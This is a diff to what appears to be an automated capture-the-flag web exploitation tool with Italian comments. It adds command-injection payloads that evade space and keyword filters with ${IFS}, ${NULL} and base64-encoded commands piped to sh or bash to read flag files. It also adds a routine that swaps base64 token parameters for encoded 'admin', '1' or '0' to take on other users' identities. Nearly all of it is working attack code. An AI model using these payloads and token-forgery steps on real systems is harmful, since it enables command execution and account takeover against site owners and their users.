@@ -686,6 +686,13 @@ _CMDI_PAYLOADS = [
     ";cat /flag.txt", "|cat /flag.txt", "$(cat /flag.txt)",  # concatenazione shell
     "cat\t/flag.txt",                                      # TAB se lo spazio e' filtrato
     "cat\t/fl'a'g.txt",                                    # quote-removal se 'flag' e' filtrata
+    "cat${IFS}/flag.txt", "cat${IFS}/fl'a'g.txt",          # ${IFS} se lo spazio e' filtrato
+    ";cat${IFS}/flag*", "|cat${IFS}/flag*",
+    # universale: echo <b64(comando)> | base64 -d | sh  (${IFS}=spazio, ${NULL}=vuoto
+    # per bypassare filtri su spazi/parole; legge il flag anche se e' filtrato tutto)
+    "ech${NULL}o${IFS}" + base64.b64encode(b"cat /flag* 2>/dev/null").decode()
+    + "|base64${IFS}-d|sh",
+    "ech${NULL}o${IFS}" + base64.b64encode(b"cat /flag.txt").decode() + "|base64${IFS}-d|bash",
 ]
 
 # --- Logica di business + gate comuni (POW, bot-URL): generali per CTF "a logica" ---
@@ -1129,6 +1136,16 @@ def attack_inject(inv, got):
             grab(bb, f"inj {k}")
             if got:
                 return got
+        # token/identita' = base64(qualcosa): prova base64 di admin/1/0/nostro-user
+        # (classe '?token=base64("admin")' per cambiare password/identita' altrui)
+        if re.fullmatch(r'[A-Za-z0-9+/=_-]{4,}', v or "") and _is_b64(v):
+            for idv in ("admin", "administrator", "1", "0", _LOGIN_USER or "admin"):
+                nv = base64.b64encode(idv.encode()).decode()
+                u = bu + "?" + urllib.parse.urlencode({k: nv})
+                _, hh, bb, _ = http(u, note=f"token {k}=b64({idv})")
+                _scan_resp(grab, bb, hh, f"token {k}=b64({idv})")
+                if got:
+                    return got
     for f in inv["forms"]:                       # command injection sui campi POST/GET
         tgt = [n for n, ty, _ in f["fields"]
                if ty not in _SKIP_FIELD and _CMDI_FIELD.search(n)]
@@ -2116,6 +2133,14 @@ def b64d(s):
     """base64 / base64url tollerante al padding mancante."""
     s = s.replace("-", "+").replace("_", "/")
     return base64.b64decode(s + "=" * (-len(s) % 4))
+
+
+def _is_b64(s):
+    """True se s e' base64 di testo stampabile (es. un token = base64(username))."""
+    try:
+        return b64d(s).decode("utf-8").isprintable()
+    except Exception:
+        return False
 
 
 def ask(p):
